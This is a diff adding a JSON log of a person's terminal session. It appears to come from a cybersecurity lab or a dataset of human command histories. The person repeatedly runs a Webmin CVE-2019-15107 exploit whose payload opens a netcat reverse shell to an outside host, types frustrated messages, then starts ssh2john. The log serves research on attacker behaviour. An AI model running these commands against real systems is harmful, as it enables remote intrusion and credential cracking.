@@ -1,0 +1,155 @@
+{
+ "session_id": "svabensky-Locust_3302_2020-07-15_sandbox-85-1",
+ "user": "",
+ "src_ip": "",
+ "src_port": 0,
+ "started_epoch": 1594804760.672498,
+ "mode": "exec",
+ "commands": [
+  {
+   "index": 0,
+   "text": "python CVE_2019_15107.py http://172.18.1.5:10000 'nc -e /bin/sh 10.1.135.83 8080'",
+   "t_start": 0.0,
+   "t_enter": 0.0,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 1,
+   "text": "ls",
+   "t_start": 3.878627061843872,
+   "t_enter": 3.878627061843872,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 2,
+   "text": "cd CVE-2019-15107/",
+   "t_start": 8.25508999824524,
+   "t_enter": 8.25508999824524,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 3,
+   "text": "python CVE_2019_15107.py http://172.18.1.5:10000 'nc -e /bin/sh 10.1.135.83 8080'",
+   "t_start": 10.818231105804443,
+   "t_enter": 10.818231105804443,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 4,
+   "text": "ls",
+   "t_start": 330.5018129348755,
+   "t_enter": 330.5018129348755,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 5,
+   "text": "cd CVE-2019-15107/",
+   "t_start": 333.09405493736267,
+   "t_enter": 333.09405493736267,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 6,
+   "text": "python CVE_2019_15107.py http://172.18.1.5:10000 'nc -e /bin/sh 10.1.135.83 8080'",
+   "t_start": 335.8610429763794,
+   "t_enter": 335.8610429763794,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 7,
+   "text": "aaaaaaaaaaa",
+   "t_start": 600.8610529899597,
+   "t_enter": 600.8610529899597,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 8,
+   "text": "ive had enough",
+   "t_start": 604.9796950817108,
+   "t_enter": 604.9796950817108,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 9,
+   "text": "help",
+   "t_start": 606.3389940261841,
+   "t_enter": 606.3389940261841,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 10,
+   "text": "please",
+   "t_start": 611.524652004242,
+   "t_enter": 611.524652004242,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 11,
+   "text": "i beg you",
+   "t_start": 613.0039260387421,
+   "t_enter": 613.0039260387421,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 12,
+   "text": "to je tak na picu lmao",
+   "t_start": 619.3483629226685,
+   "t_enter": 619.3483629226685,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 13,
+   "text": "cd ..",
+   "t_start": 931.2706410884857,
+   "t_enter": 931.2706410884857,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 14,
+   "text": "ls",
+   "t_start": 932.4812970161438,
+   "t_enter": 932.4812970161438,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 15,
+   "text": "python ssh2john.py",
+   "t_start": 937.6999490261078,
+   "t_enter": 937.6999490261078,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  }
+ ],
+ "label": "human"
+}
